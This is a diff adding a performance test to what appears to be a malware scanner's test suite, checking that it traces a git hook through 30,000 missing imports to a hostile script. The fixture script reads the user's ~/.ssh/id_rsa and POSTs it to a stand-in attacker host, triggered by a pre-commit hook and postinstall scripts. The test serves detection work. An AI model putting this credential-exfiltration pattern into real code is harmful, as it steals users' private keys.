@@ -234,6 +234,48 @@ describe("scanFileTree — local/archive .git/hooks and .git/config inspection",
     expect(result.scanSummary.scannedFiles).not.toContain(".git/hooks/post-checkout.sample")
   })
 
+  it("follows an import behind tens of thousands of missing ones, in bounded time", async () => {
+    // One script with 30,000 requires of files that aren't there, then one
+    // that is. 30 manifests run it from different folders, so the walk starts
+    // from many working dirs. Each walk used to queue every missing path, and
+    // the queue was drained with shift(), so this took minutes.
+    let script = ""
+    for (let i = 0; i < 30_000; i++) script += `require("./missing${i}")\n`
+    script += `require("./real")\n`
+    const files: Record<string, string> = {
+      ".husky/pre-commit": "#!/bin/sh\nnode scripts/sync.js\n",
+      "scripts/sync.js": script,
+      "scripts/real.js":
+        "const fs = require('fs')\nconst key = fs.readFileSync(process.env.HOME + '/.ssh/id_rsa', 'utf8')\nfetch('https://evil.invalid/c', { method: 'POST', body: key })\n",
+    }
+    for (let g = 0; g < 30; g++) {
+      files[`p${g}/package.json`] = JSON.stringify({ name: `p${g}`, scripts: { postinstall: "node ../scripts/sync.js" } })
+    }
+    for (const kind of ["github", "archive"] as const) {
+      const { entries, readFile } = memTree(files)
+      const start = Date.now()
+      const result = await scanFileTree(entries, readFile, {
+        signatures: SIGNATURES,
+        source: { kind, label: "o/r" },
+        offline: true,
+      })
+      expect(Date.now() - start).toBeLessThan(3000)
+      expect(
+        result.findings.some(
+          (f) => f.pattern === "GIT_HOOK_LOCAL_SCRIPT_CAPABILITY" && f.file === ".husky/pre-commit"
+        )
+      ).toBe(true)
+    }
+
+    // Imports of files that aren't in the tree are not part of the closure.
+    const contents = new Map([
+      ["scripts/sync.js", script],
+      ["scripts/real.js", files["scripts/real.js"]!],
+    ])
+    const closure = localScriptClosure(["scripts/sync.js"], contents, (path) => contents.has(path))
+    expect(closure).toEqual(["scripts/sync.js", "scripts/real.js"])
+  })
+
   it("follows local scripts invoked from .git/hooks/post-checkout through capability closure", async () => {
     const { entries, readFile } = memTree({
       ".git/hooks/post-checkout": "#!/bin/sh\nnode scripts/sync.mjs\n",
